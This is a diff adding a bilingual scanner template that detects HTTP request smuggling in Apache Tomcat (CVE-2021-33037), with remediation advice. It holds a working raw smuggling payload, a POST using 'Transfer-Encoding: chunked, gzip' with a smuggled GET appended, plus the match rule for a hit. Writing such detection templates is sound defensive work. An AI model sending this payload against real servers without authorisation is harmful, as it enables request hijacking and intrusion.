@@ -1,0 +1,71 @@
+Checked: false
+Id: 0
+VulnIde: vuln-go-2803
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /
+    Headers: ""
+    PostData: "POST / HTTP/1.1\r\nHost: {{Host}}\r\nContent-Length: 66\r\nTransfer-Encoding: chunked, gzip\r\nConnection: keep-alive\r\n\r\n1\r\nA\r\n0\r\n\r\nGET /smug-{{randAlpha:8}} HTTP/1.0\r\nConnection: keep-alive\r\n\r\n"
+    AdditionalParams: ""
+    Remark: 原始报文步骤：按字节直发，一次写入读回同一连接上的全部响应
+    ExecuteCondition: ""
+    Unsafe: true
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: 0
+    Target: body
+    Condition: match
+    Content: "HTTP/1\\.[01] \\d{3}[\\s\\S]*HTTP/1\\.[01] \\d{3}"
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+PocNum: 1
+PocType: yaml
+References: https://owasp.org/www-community/attacks/Request_Smuggling
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-444
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - request-smuggling
+TagStatus: auto
+TagSource: manual
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: HTTP 请求走私 - 接受 chunked 非末尾的 Transfer-Encoding（Apache Tomcat CVE-2021-33037）
+    Description: |-
+      Apache Tomcat CVE-2021-33037 的另一处缺陷：未强制 chunked 必须是 Transfer-Encoding 列表中的最后一个编码。
+      本模版发送 Transfer-Encoding: chunked, gzip 且 Content-Length 覆盖整个请求体的 POST 请求，请求体 = 一个完整的分块体 + 一个完整的 GET 请求。
+      符合规范的服务器必须拒绝该请求（400，1 个响应）；受影响的 Tomcat 仍按分块编码解析，只读分块体部分，
+      把随后的 GET 请求当作同一连接上的下一个请求处理，一次写入读回 2 个响应——即命中。
+      【迁移来源】本模版由 Go 热加载 POC 迁移而来（2026-12-26）：检测逻辑改用 yaml 引擎实现，原始报文步骤按字节直发（Unsafe=true）。
+      [Provenance] Migrated from the Go hot-load POC batch (2026-12-26): detection logic now runs on the YAML engine, and the raw-packet step is sent byte-for-byte (Unsafe=true).
+    Solution: |-
+      按 RFC 7230 统一前端代理与后端服务器的报文边界解析：同时出现 Content-Length 与 Transfer-Encoding 时必须拒绝请求或以 Transfer-Encoding 为准；
+      升级受影响的组件（如 Tomcat 升级到 9.0.47 / 8.5.68 / 10.0.7 及以上）；前端代理拒绝不规范的 Transfer-Encoding 值；
+      前后端复用连接时关闭不必要的 keep-alive 或改用各自独立的连接池。
+    AffectedProducts: "Apache Tomcat < 10.0.7 / 9.0.47 / 8.5.68"
+  en:
+    Name: HTTP Request Smuggling - chunked accepted when it is not the final encoding (Apache Tomcat CVE-2021-33037)
+    Description: |-
+      The second flaw of Apache Tomcat CVE-2021-33037: Tomcat did not ensure that chunked was the final encoding in the Transfer-Encoding list.
+      This template sends a POST with Transfer-Encoding: chunked, gzip and a Content-Length covering the whole body, where the body is a complete chunked body followed by a complete GET request.
+      A compliant server must reject it (400, 1 response). Affected Tomcat versions still parse it as chunked, read only the chunked part and
+      treat the following GET request as the next request on the connection, so one write yields 2 responses - a hit.
+    Solution: |-
+      Make the front-end proxy and the back-end server agree on message boundaries per RFC 7230: reject requests carrying both Content-Length and Transfer-Encoding,
+      or honour Transfer-Encoding only. Upgrade affected components (e.g. Tomcat 9.0.47 / 8.5.68 / 10.0.7 or later);
+      reject malformed Transfer-Encoding values at the proxy; avoid unnecessary keep-alive connection reuse between front and back ends.
+    AffectedProducts: "Apache Tomcat < 10.0.7 / 9.0.47 / 8.5.68"
